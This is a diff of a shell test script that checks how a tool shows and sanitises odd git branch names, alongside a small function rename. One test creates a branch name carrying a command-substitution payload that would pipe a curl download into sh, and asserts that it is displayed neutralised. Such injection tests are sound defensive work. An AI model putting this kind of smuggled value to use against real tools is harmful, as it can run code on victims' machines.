@@ -278,7 +278,7 @@ well "odd_names: nor the name of a branch it stands on" \
 is "odd_names: names are made safe as sandbox-common.sh does it" \
   "$(sed -n '/^_ac_term() {/,/^}/p' "$ENGINE_DIR/sandbox-common.sh")" "$(sed -n '/^_ac_term() {/,/^}/p' "$SCRIPT")"
 is "odd_names: and those from the remote are shown as copies-lib.sh does it" \
-  "$(sed -n '/^_copies_shown() {/,/^}/p' "$ENGINE_DIR/copies-lib.sh")" "$(sed -n '/^_copies_shown() {/,/^}/p' "$SCRIPT")"
+  "$(sed -n '/^copies_shown() {/,/^}/p' "$ENGINE_DIR/copies-lib.sh")" "$(sed -n '/^copies_shown() {/,/^}/p' "$SCRIPT")"
 world reads_like_ours; long="feat/$(printf 'x%.0s' {1..80})"; g "$C" checkout -qb 'main.Now"run$(curl${IFS}x|sh)'
 stays "odd_names: nor can one read like a sentence of ours" ": it is on main.Now?run??curl??IFS?x?sh?, not on main"
 g "$C" checkout -qb "$long"; stays "odd_names: one that is too long is cut" ": it is on ${long:0:60}..., not on main"
